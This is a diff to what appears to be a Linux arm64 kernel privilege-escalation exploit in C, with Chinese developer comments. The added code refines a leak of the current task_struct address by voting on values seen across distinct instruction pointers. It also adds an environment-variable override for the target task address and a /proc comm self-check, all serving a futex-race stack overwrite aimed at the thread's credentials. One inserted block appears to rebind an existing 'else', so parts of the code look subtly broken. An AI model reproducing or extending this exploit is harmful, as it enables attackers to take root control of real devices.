@@ -127,7 +127,8 @@ int g_stamp_shift = 0;   /* ★2296：整体平移涂写内容，不改变窗口
 #define CL_TIMEOUT_MS      200
 
 static uint64_t g_text, g_cur;
-static uint64_t g_my_cred;   /* ★2447: 本线程 cred 地址 */
+static uint64_t g_my_cred;
+static uint64_t g_ipv_pick; static int g_ipv_ips;   /* ★2447: 本线程 cred 地址 */
 static uint64_t g_slab_cur = 0;   /* ★2380: slab 众数，供 run_stage 使用 */
 static uint64_t g_pc, g_right, g_lock, g_task;
 static uint64_t g_fake_lock, g_zero_val, g_zero_tgt, g_my_cred;
@@ -1239,9 +1240,44 @@ static int leak_current_v4(void)
         { uint64_t b2 = 0; int c2 = 0;
           for (si = 0; si < sn; si++) if (sc[si] > c2) { c2 = sc[si]; b2 = sv[si]; }
           if (b2) { g_cur = b2; g_slab_cur = b2; }   /* ★2380: 同时存全局，防止被 g_cur=bv 覆盖 */
+    /* ★A669: 按"出现过的不同 IP 数"投票 —— current 会在很多函数里出现，
+     * 而 crypto 状态/临时对象只出现在少数热点 IP。这是区分二者的语义判据。*/
+    {   uint64_t vv[64]; int vip[64]; int vn = 0, vi, vj, kk;
+        for (i = 0; i < n; i++) {
+            uint64_t v = rs[i].x19;
+            if ((v >> 36) != 0xffffffcULL) continue;
+            if (v & 7) continue;
+            if ((v & 0xfff) == 0) continue;
+            for (vj = 0; vj < vn; vj++) if (vv[vj] == v) break;
+            if (vj == vn) { if (vn >= 64) continue; vv[vn] = v; vip[vn] = 0; vn++; }
+            /* 统计该值在多少个不同 IP 上出现过：用一个位图式的小数组近似（记前若干 IP） */
+            {   static uint64_t seen_ip[64][8];
+                int s2, dup = 0;
+                if (vj < 64) {
+                    for (s2 = 0; s2 < 8; s2++) if (seen_ip[vj][s2] == rs[i].ip) { dup = 1; break; }
+                    if (!dup) { for (s2 = 0; s2 < 8; s2++) if (!seen_ip[vj][s2]) { seen_ip[vj][s2] = rs[i].ip; break; } vip[vj]++; }
+                }
+            }
+        }
+        {   int b2 = -1;
+            for (vi = 0; vi < vn; vi++) if (b2 < 0 || vip[vi] > vip[b2]) b2 = vi;
+            printf("[ipv] nvals=%d\n", vn);
+            for (vi = 0; vi < vn && vi < 5; vi++)
+                printf("[ipv]   0x%llx ips=%d\n", (unsigned long long)vv[vi], vip[vi]);
+            if (b2 >= 0) { g_ipv_pick = vv[b2]; g_ipv_ips = vip[b2];
+                           printf("[ipv] pick=0x%llx (most distinct IPs=%d)\n",
+                                  (unsigned long long)vv[b2], vip[b2]); }
+        }
+    }
+
           /* ★A666: slab 众数已经足够可信就直接成功返回 —— 之前这里返回 0，
            * 调用链会继续跑 v2/v1 并把 g_cur 覆盖成垃圾（这就是"靶永远不对"的最后一环）。
            * 判据：票数 ≥200 且占样本 1% 以上（实测 current 4305/14563 ≈ 30%，第二名仅 123）。*/
+          if (g_ipv_pick && g_ipv_ips >= 3) {
+              printf("[+] current=0x%llx (distinct-IP vote ips=%d)\n",
+                     (unsigned long long)g_ipv_pick, g_ipv_ips);
+              g_cur = g_ipv_pick; g_slab_cur = g_ipv_pick; free(rs); return 1;
+          }
           if (b2 && c2 >= 200) {
               printf("[+] current=0x%llx (slab vote hits=%d)\n", (unsigned long long)b2, c2);
               g_cur = b2; g_slab_cur = b2;
@@ -3515,6 +3551,10 @@ static void *w_thr(void *a)
     /* no syscall between the requeue and the deliberate stack write */
     waitv(&g_stamp_go);
     /* ★A619: 泄漏放在 R1 之后、盖章之前 —— 放在线程开头会拖慢 R1 导致 r1-failed。*/
+    if (getenv("G12_TASK_ADD")) {   /* ★A669: 直接指定候选 task 地址（写验证用） */
+        g_task = (uint64_t)strtoull(getenv("G12_TASK_ADD"), NULL, 0);
+        { char _m[96]; snprintf(_m, sizeof _m, "task-add gtask=%llx", (unsigned long long)g_task); mark(_m); }
+    }
     if (getenv("G12_LEAK_IN_W")) {
         int ok = 0;
         if (!ok) ok = leak_current_v4();
@@ -4107,6 +4147,13 @@ static int run_stage(uint64_t pc, uint64_t right)
                 if (_cn2 > 0) { int _z2; _cc2[_cn2] = 0;
                     for (_z2 = 0; _z2 < _cn2; _z2++) if (_cc2[_z2] == '\n') _cc2[_z2] = 0;
                     { char _cm2[128]; snprintf(_cm2, sizeof _cm2, "maincomm=[%s] n=%d", _cc2, _cn2); mark(_cm2); } }
+            if (getenv("G12_COMM_SELF_CHECK")) {   /* ★A669: W 线程的 comm */
+                char _pw[64]; int _fw; snprintf(_pw, sizeof _pw, "/proc/self/task/%d/comm", (int)g_tid_w);
+                _fw = open(_pw, O_RDONLY);
+                if (_fw >= 0) { char _cw[64]; int _nw = (int)read(_fw, _cw, sizeof _cw - 1); close(_fw);
+                    if (_nw > 0) { int _zw; _cw[_nw] = 0;
+                        for (_zw = 0; _zw < _nw; _zw++) if (_cw[_zw] == '\n') _cw[_zw] = 0;
+                        { char _mw[128]; snprintf(_mw, sizeof _mw, "wcomm=[%s] n=%d", _cw, _nw); mark(_mw); } } } }
                 else mark("maincomm-read-fail");
             }
             { int _n5, _hit = -1, _first = -1;
